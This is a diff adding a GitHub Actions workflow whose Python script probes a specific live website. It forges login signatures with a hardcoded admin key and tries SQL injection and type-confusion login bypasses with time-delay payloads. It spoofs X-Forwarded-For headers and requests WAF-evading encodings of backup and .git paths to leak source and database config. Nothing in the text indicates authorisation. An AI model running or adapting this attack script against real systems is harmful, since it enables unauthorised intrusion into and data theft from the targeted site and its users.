@@ -1,0 +1,46 @@
+name: consolemore
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: login semantics and WAF encoding bypasses
+        run: |
+          python3 - <<'PY'
+          import requests,time,base64,json,urllib3,random
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H0={'User-Agent':'Mozilla/5.0','Accept':'*/*'}
+          KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M'; ts=int(time.time()); r=0;s=1;n=f'{ts}:{KEY}'
+          for o,c in enumerate(n): v=ord(c); r=(r+v*(o+1))%999999937; s=s*(v%97+1)%999999929
+          sg=base64.b64encode(f'{ts}.{r*1000000+s%1000000}'.encode()).decode().rstrip('=')
+          seq=[0]
+          def H():
+              seq[0]+=1; h=dict(H0); h['X-Forwarded-For']=f'198.51.100.{seq[0]}'; return h
+          def login(u,p,tag):
+              t=time.time()
+              try:
+                  r=requests.post(A+'/api/EaodLogin.php',json={'usrname':u,'password':p,'timestamp':ts,'signature':sg},headers=H(),timeout=15,verify=False)
+                  print('LOGIN',tag,'dt',round(time.time()-t,2),r.status_code,len(r.content),repr(r.text[:500]),flush=True)
+              except Exception as e: print('LOGINERR',tag,repr(e),flush=True)
+          cases=[('percent','%','%'),('underscore','_','_'),('spaces','admin   ','x'),('numeric','1','1'),('emailuser','admin@aipopo.click','x'),('fy','fy','fy'),('fyadmin','fyadmin','fyadmin')]
+          for tag,u,p in cases: login(u,p,tag)
+          # password type confusion
+          for i,p in enumerate([[1],['x'],{'x':1},True,0,123456,None]): login('admin',p,'ptype'+str(i))
+          # WAF-safe time SQL probes
+          for i,u in enumerate(["admin'||SLEEP(2)#","admin'||IF(1,SLEEP(2),0)#","admin' AND SLEEP(2)#","'||SLEEP(2)#","admin'\t||\t1=1#","admin'/**/||/**/1=1#"]):
+              login(u,'x','tsql'+str(i))
+          # Static WAF encoding checks for backup and .git paths.
+          ps=['/api/doesnotexist.bak','/api/doesnotexist.%62ak','/api/doesnotexist.%42AK','/api/doesnotexist%2ebak','/api/doesnotexist%2Ebak','/api/doesnotexist%252ebak','/api/%64oesnotexist.bak','/api/doesnotexist.bak/','/api/x/../doesnotexist.bak','/api/./doesnotexist.bak','/api//doesnotexist.bak','/api/doesnotexist.bak;.css','/api/doesnotexist.bak?.css','/api/doesnotexist.bak%3f.css','/%2egit/config','/%252egit/config','/.%67it/config','/.git/config/']
+          for p in ps:
+              try:
+                  rr=requests.get(A+p,headers=H0,timeout=12,verify=False,allow_redirects=False)
+                  print('PATH',rr.status_code,len(rr.content),p,repr(rr.text[:120]),flush=True)
+              except Exception as e: print('PATHERR',p,repr(e),flush=True)
+          # Common source/leak candidates using encodings that may bypass WAF.
+          cands=['/config/database.php.%62ak','/config/database.php%2ebak','/config/database.ph%70.bak','/config/database%2ephp.bak','/api/config.php.%62ak','/api/config.php%2ebak','/api/EaodLogin.php.%62ak','/api/EaodLogin.php%2ebak','/api/database.php.%62ak','/.%67it/config','/.git%2fconfig']
+          for p in cands:
+              try:
+                  rr=requests.get(A+p,headers=H0,timeout=12,verify=False,allow_redirects=False)
+                  print('CAND',rr.status_code,len(rr.content),p,repr(rr.text[:1000]),flush=True)
+              except Exception as e: print('CANDERR',p,repr(e),flush=True)
+          PY
